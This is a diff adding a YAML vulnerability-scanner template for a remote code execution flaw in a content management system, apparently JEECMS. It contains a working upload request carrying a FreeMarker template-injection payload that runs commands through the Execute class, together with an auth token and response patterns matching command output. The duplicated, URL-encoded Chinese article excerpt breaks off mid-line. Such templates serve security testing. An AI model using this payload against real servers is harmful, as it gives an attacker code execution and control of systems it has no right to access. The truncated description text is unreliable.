@@ -1,0 +1,127 @@
+Id:
+VulnIde: 'vuln-Tss-6338'
+Name: '某内容管理系统 RCE 漏洞分析'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/member/upload/o_upload'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:84.0)  Firefox/84.0
+      Accept: text/html,application/xhtml+XML,application/XML;q=0.9,image/webp,*/*;q=0.8
+      JEECMS-Auth-Token: eyJhbGciOiJIUzUxMiJ9.eyJzdWIiOiJ1c2VyMTIzNDU2IiwiY3JlYXRlZCI6MTYxMDQ0MDA5NzA4NywidXNlclNvdXJjZSI6ImFkbWluIiwiZXhwIjoxNjExMzA0MDk3fQ.12x-PtfuHIIC3aF7vV7kocd6KRwZr72SVUxbm74FdjD2WHKZ9IZm1n0cVMZdVgoFuzLuF4a8DKqmFhYX07mc5g
+      Content-Type: multipart/form-data; boundary=---------------------------1250178961143214655620108952
+    PostData: |-
+      -----------------------------1250178961143214655620108952
+      Content-Disposition: form-data;
+      Content-Type: text/html
+      ${site.getClass().getProtectionDomain().getClassLoader().loadClass("freemarker.template.ObjectWrapper").getField("DEFAULT_WRAPPER").get(null).newInstance(site.getClass().getProtectionDomain().getClassLoader().loadClass("freemarker.template.utility.Execute"), null)(cmd)}
+      -----------------------------1250178961143214655620108952
+      Content-Disposition: form-data;
+      File
+      -----------------------------1250178961143214655620108952--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】某内容管理系统 RCE 漏洞分析
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/oXIUMQwn9913Rp8LWZcxcQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E%3Cstrong%3E本文首发于****奇安信攻防社区%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E社区有奖征稿%3C/strong%3E%3C/p%3E
+  %3Cp%3E· 基础稿费、额外激励、推荐作者、连载均有奖励，年度投稿 top3 还有神秘大奖！%3C/p%3E
+  %3Cp%3E· 将稿件提交至奇安信攻防社区（点击底部 阅读原文 ，加入社区）%3C/p%3E
+  %3Cp%3E%3Ca href="https://mp.weixin.qq.com/s?__biz=MzI2NzY5MDI3NQ==&mid=2247489051&idx=1&sn=0f4d1ba03debd5bbe4d7da69bc78f4f8&scene=21#wechat_redirect"%3E点击链接了解征稿详情%3C/a%3E%3C/p%3E
+  %3Ch3%3E%3Cstrong%3E0x01 前言%3C/strong%3E%3C/h3%3E
+  %3Cp%3ECMS 对用户输入校验不严，攻击者可以配合前台任意文件上传和服务端模板注入执行任意代码，从而控制服务器权限。%3C/p%3E
+  %3Ch3%3E%3Cstrong%3E0x02 任意注册%3C/strong%3E%3C/h3%3E
+  %3Cp%3E首先需要先登录会员。如果站点正常开放会员注册的话，直接注册即可。%3C/p%3E
+  %3Cp%3E但对于一种更严格的情况，就是当站点关闭会员注册时，需要通过别的手段来登录。这里可以利用第三方登录的功能，通过 / thirdParty/bind 接口可以实现注册并且能够直接登录（该接口在关闭第三方登录时仍旧有效）。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /thirdParty/bind HTTP/1.1
+  Host: 192.168.17.128
+  User-Agent: Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:84.0) Gecko/20100101 Firefox/84.0
+  Accept: */*
+  Accept-Language: en-US,en;q=0.5
+  Accept-Encoding: gzip, def
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12563）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112563
+  https://mp.weixin.qq.com/s/oXIUMQwn9913Rp8LWZcxcQ
+  https://mp.weixin.qq.com/s?__biz=MzI2NzY5MDI3NQ==&mid=2247489051&idx=1&sn=0f4d1ba03debd5bbe4d7da69bc78f4f8&scene=21#wechat_redirect
+  http://mp.weixin.qq.com/s?__biz=MzI2NzY5MDI3NQ==&mid=2247490085&idx=1&sn=2a9d747c2fe5de3f04aecfb3d8583a35&chksm=eafa5269dd8ddb7f8196c3677df6056c0b71082cef769b9b56c9e0e462a06924d24a201f38a0&scene=21#wechat_redirect
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 某内容管理系统 RCE 漏洞分析
+    Description: |
+      【语料描述】某内容管理系统 RCE 漏洞分析
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/oXIUMQwn9913Rp8LWZcxcQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E%3Cstrong%3E本文首发于****奇安信攻防社区%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E社区有奖征稿%3C/strong%3E%3C/p%3E
+      %3Cp%3E· 基础稿费、额外激励、推荐作者、连载均有奖励，年度投稿 top3 还有神秘大奖！%3C/p%3E
+      %3Cp%3E· 将稿件提交至奇安信攻防社区（点击底部 阅读原文 ，加入社区）%3C/p%3E
+      %3Cp%3E%3Ca href="https://mp.weixin.qq.com/s?__biz=MzI2NzY5MDI3NQ==&mid=2247489051&idx=1&sn=0f4d1ba03debd5bbe4d7da69bc78f4f8&scene=21#wechat_redirect"%3E点击链接了解征稿详情%3C/a%3E%3C/p%3E
+      %3Ch3%3E%3Cstrong%3E0x01 前言%3C/strong%3E%3C/h3%3E
+      %3Cp%3ECMS 对用户输入校验不严，攻击者可以配合前台任意文件上传和服务端模板注入执行任意代码，从而控制服务器权限。%3C/p%3E
+      %3Ch3%3E%3Cstrong%3E0x02 任意注册%3C/strong%3E%3C/h3%3E
+      %3Cp%3E首先需要先登录会员。如果站点正常开放会员注册的话，直接注册即可。%3C/p%3E
+      %3Cp%3E但对于一种更严格的情况，就是当站点关闭会员注册时，需要通过别的手段来登录。这里可以利用第三方登录的功能，通过 / thirdParty/bind 接口可以实现注册并且能够直接登录（该接口在关闭第三方登录时仍旧有效）。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /thirdParty/bind HTTP/1.1
+      Host: 192.168.17.128
+      User-Agent: Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:84.0) Gecko/20100101 Firefox/84.0
+      Accept: */*
+      Accept-Language: en-US,en;q=0.5
+      Accept-Encoding: gzip, def
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12563）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12563)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12563). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
